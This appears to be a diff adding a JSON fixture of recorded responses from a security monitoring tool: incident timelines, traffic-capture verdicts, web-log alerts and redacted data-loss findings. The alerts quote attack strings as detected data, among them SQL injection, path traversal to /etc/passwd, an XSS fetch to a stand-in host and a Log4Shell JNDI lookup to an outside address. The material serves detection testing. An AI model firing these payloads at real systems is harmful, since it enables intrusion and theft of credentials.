+     "at": "2027-01-01T08:06:53.007481+00:00",
+     "id": 11,
+     "kind": "change",
+     "outcome": "done",
+     "text": "Changed the status from open to resolved."
+    },
+    {
+     "actor": "theo",
+     "at": "2027-01-01T08:06:51.007481+00:00",
+     "id": 12,
+     "kind": "change",
+     "outcome": "done",
+     "text": "Assigned it to theo."
+    }
+   ],
+   "title": "Path traversal attempt",
+   "updated_at": "2027-01-01T08:06:51.007481+00:00"
+  },
+  "GET /incidents/2": {
+   "advice": "Find every Java service behind this address and confirm it runs Log4j 2.17.1 or newer.",
+   "assignee": "anika",
+   "blocked": true,
+   "blocked_until": "2027-01-02T23:00:51.006979+00:00",
+   "closed_at": "2027-01-01T05:00:51.007481+00:00",
+   "event_count": 1,
+   "events": [
+    {
+     "at": "2027-01-01T04:06:51.007481+00:00",
+     "detail": "GET / HTTP/1.1 ${jndi:ldap://198.51.100.200:1389/a}",
+     "id": 5,
+     "incident_id": 2,
+     "rule_id": "TRD-1004",
+     "severity": "critical",
+     "source": "http",
+     "src_ip": "198.51.100.200",
+     "technique": "T1190",
+     "title": "Log4Shell attempt"
+    }
+   ],
+   "id": 2,
+   "opened_at": "2027-01-01T04:06:51.007481+00:00",
+   "rule_id": "TRD-1004",
+   "severity": "critical",
+   "source": "http",
+   "src_ip": "198.51.100.200",
+   "status": "resolved",
+   "summary": "GET / HTTP/1.1 ${jndi:ldap://198.51.100.200:1389/a}",
+   "technique": "T1190",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T04:06:53.007481+00:00",
+     "id": 2,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-1004."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T04:06:51.007481+00:00",
+     "id": 3,
+     "kind": "response",
+     "outcome": "done",
+     "text": "Blocked 198.51.100.200 for 24 hours."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T04:06:52.007481+00:00",
+     "id": 4,
+     "kind": "response",
+     "outcome": "skipped",
+     "text": "No email was sent, because email isn't set up."
+    },
+    {
+     "actor": "anika",
+     "at": "2027-01-01T04:48:53.007481+00:00",
+     "id": 5,
+     "kind": "change",
+     "outcome": "done",
+     "text": "Assigned it to anika."
+    },
+    {
+     "actor": "anika",
+     "at": "2027-01-01T04:54:51.007481+00:00",
+     "id": 6,
+     "kind": "note",
+     "outcome": "done",
+     "text": "We run no Java on this machine, so there is nothing to patch."
+    },
+    {
+     "actor": "anika",
+     "at": "2027-01-01T05:00:52.007481+00:00",
+     "id": 7,
+     "kind": "change",
+     "outcome": "done",
+     "text": "Changed the status from open to resolved."
+    }
+   ],
+   "title": "Log4Shell attempt",
+   "updated_at": "2027-01-01T05:00:51.007481+00:00"
+  },
+  "POST /traffic/check port-scan": {
+   "name": "port-scan.pcap",
+   "threats": 1,
+   "verdicts": [
+    {
+     "advice": "Close ports you don't need, and block the address if you don't know it.",
+     "confidence": 1.0,
+     "label": "port scan",
+     "reasons": [
+      "Tried 100 different ports in a minute. Normal traffic stays under 5.",
+      "97% of its connections were refused or ignored."
+     ],
+     "severity": "medium",
+     "source": "10.77.0.1",
+     "start": "2027-01-01T21:46:29.018943+00:00",
+     "target": "10.77.0.2",
+     "technique": "T1046",
+     "threat": true,
+     "values": {
+      "average_packet": 43.883,
+      "bytes_received": 4012,
+      "bytes_sent": 4520,
+      "connections": 100,
+      "hosts": 1,
+      "login_share": 0.06,
+      "packets_per_second": 20.876,
+      "ports": 100,
+      "sent_share": 0.53,
+      "unanswered_share": 0.97
+     }
+    }
+   ],
+   "windows": 1
+  },
+  "POST /traffic/check password-guessing": {
+   "name": "password-guessing.pcap",
+   "threats": 2,
+   "verdicts": [
+    {
+     "advice": "Turn on two-factor authentication or key-only sign-in for the service, and block the address.",
+     "confidence": 0.977,
+     "label": "password guessing",
+     "reasons": [
+      "100% of its connections went to remote sign-in ports."
+     ],
+     "severity": "high",
+     "source": "10.77.0.1",
+     "start": "2027-01-01T21:49:41.460779+00:00",
+     "target": "10.77.0.2",
+     "technique": "T1110",
+     "threat": true,
+     "values": {
+      "average_packet": 221.636,
+      "bytes_received": 44973,
+      "bytes_sent": 46322,
+      "connections": 19,
+      "hosts": 1,
+      "login_share": 1.0,
+      "packets_per_second": 11.367,
+      "ports": 1,
+      "sent_share": 0.507,
+      "unanswered_share": 0.0
+     }
+    },
+    {
+     "advice": "Turn on two-factor authentication or key-only sign-in for the service, and block the address.",
+     "confidence": 0.744,
+     "label": "password guessing",
+     "reasons": [
+      "100% of its connections went to remote sign-in ports."
+     ],
+     "severity": "high",
+     "source": "10.77.0.1",
+     "start": "2027-01-01T21:50:00.868420+00:00",
+     "target": "10.77.0.2",
+     "technique": "T1110",
+     "threat": true,
+     "values": {
+      "average_packet": 221.636,
+      "bytes_received": 26037,
+      "bytes_sent": 26818,
+      "connections": 11,
+      "hosts": 1,
+      "login_share": 1.0,
+      "packets_per_second": 11.83,
+      "ports": 1,
+      "sent_share": 0.507,
+      "unanswered_share": 0.0
+     }
+    }
+   ],
+   "windows": 2
+  },
+  "POST /traffic/check everyday-browsing": {
+   "name": "everyday-browsing.pcap",
+   "threats": 0,
+   "verdicts": [
+    {
+     "advice": "",
+     "confidence": 0.989,
+     "label": "normal",
+     "reasons": [],
+     "severity": null,
+     "source": "10.77.0.1",
+     "start": "2027-01-01T21:46:05.984448+00:00",
+     "target": "10.77.0.2",
+     "technique": null,
+     "threat": false,
+     "values": {
+      "average_packet": 58.126,
+      "bytes_received": 4697879,
+      "bytes_sent": 24529,
+      "connections": 30,
+      "hosts": 1,
+      "login_share": 0.0,
+      "packets_per_second": 70.319,
+      "ports": 1,
+      "sent_share": 0.005,
+      "unanswered_share": 0.0
+     }
+    }
+   ],
+   "windows": 1
+  },
+  "POST /check-log": {
+   "alerts": [
+    {
+     "advice": "Check whether the page that was requested builds SQL from user input, and switch it to parameterised queries.",
+     "at": "2026-12-30T21:06:37+00:00",
+     "detail": "GET /products?id=17%27%20OR%20%271%27=%271 HTTP/1.1 sqlmap/1.9.11#stable (https://sqlmap.org)",
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "198.51.100.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "advice": "If nobody on your team is testing this system, block the address.",
+     "at": "2026-12-30T21:06:37+00:00",
+     "detail": "GET /products?id=17%27%20OR%20%271%27=%271 HTTP/1.1 sqlmap/1.9.11#stable (https://sqlmap.org)",
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "198.51.100.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "advice": "Check whether the page that was requested builds SQL from user input, and switch it to parameterised queries.",
+     "at": "2026-12-30T21:07:13+00:00",
+     "detail": "GET /products?id=17%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11#stable (https://sqlmap.org)",
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "198.51.100.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "advice": "If nobody on your team is testing this system, block the address.",
+     "at": "2026-12-30T21:07:13+00:00",
+     "detail": "GET /products?id=17%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11#stable (https://sqlmap.org)",
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "198.51.100.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "advice": "Make sure the application never opens a file path taken from a request.",
+     "at": "2026-12-30T21:12:10+00:00",
+     "detail": "GET /../../../../etc/passwd HTTP/1.1 curl/8.5.0",
+     "rule_id": "TRD-1002",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "192.0.2.140",
+     "technique": "T1190",
+     "title": "Path traversal attempt"
+    },
+    {
+     "advice": "Confirm that none of these files can be downloaded from your server.",
+     "at": "2026-12-30T21:15:05+00:00",
+     "detail": "GET /.env HTTP/1.1 curl/8.5.0",
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.140",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "advice": "Confirm that none of these files can be downloaded from your server.",
+     "at": "2026-12-30T21:15:42+00:00",
+     "detail": "GET /.git/config HTTP/1.1 curl/8.5.0",
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.140",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "advice": "Escape everything users send before it is shown on a page, and add a Content-Security-Policy header.",
+     "at": "2026-12-30T21:18:46+00:00",
+     "detail": "GET /search?q=%3Cscript%3Efetch(%27//x.example%27)%3C/script%3E HTTP/1.1 Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
+     "rule_id": "TRD-1003",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "198.51.100.77",
+     "technique": "T1189",
+     "title": "Cross-site scripting attempt"
+    },
+    {
+     "advice": "Find every Java service behind this address and confirm it runs Log4j 2.17.1 or newer.",
+     "at": "2026-12-30T21:22:00+00:00",
+     "detail": "GET / HTTP/1.1 ${jndi:ldap://198.51.100.200:1389/a}",
+     "rule_id": "TRD-1004",
+     "severity": "critical",
+     "source": "http",
+     "src_ip": "198.51.100.200",
+     "technique": "T1190",
+     "title": "Log4Shell attempt"
+    }
+   ],
+   "lines": 70,
+   "name": "web-server.log",
+   "recognised": 70,
+   "total": 9
+  },
+  "POST /dlp": {
+   "matches": [
+    {
+     "column": 2,
+     "kind": "email",
+     "label": "Email address",
+     "line": 4,
+     "preview": "d***@example.com",
+     "severity": "low"
+    },
+    {
+     "column": 36,
+     "kind": "phone",
+     "label": "Phone number",
+     "line": 4,
+     "preview": "***-***-0142",
+     "severity": "low"
+    },
+    {
+     "column": 7,
+     "kind": "payment_card",
+     "label": "Payment card number",
+     "line": 5,
+     "preview": "**** **** **** 1111",
+     "severity": "high"
+    },
+    {
+     "column": 29,
+     "kind": "password",
+     "label": "Password in plain text",
+     "line": 7,
+     "preview": "[password removed]",
+     "severity": "high"
+    },
+    {
+     "column": 13,
+     "kind": "aws_key",
+     "label": "AWS access key",
+     "line": 8,
+     "preview": "****************MPLE",
+     "severity": "critical"
+    }
+   ],
+   "name": "",
+   "redacted": "Hi team,\n\nPlease refund order 4471-2200-18. The customer is Dana Whitfield\n(d***@example.com, phone ***-***-0142).\nCard: **** **** **** 1111, expires 09/29\n\nThe new server uses password=[password removed]\nand the key ****************MPLE."
+  }
+ }
+}
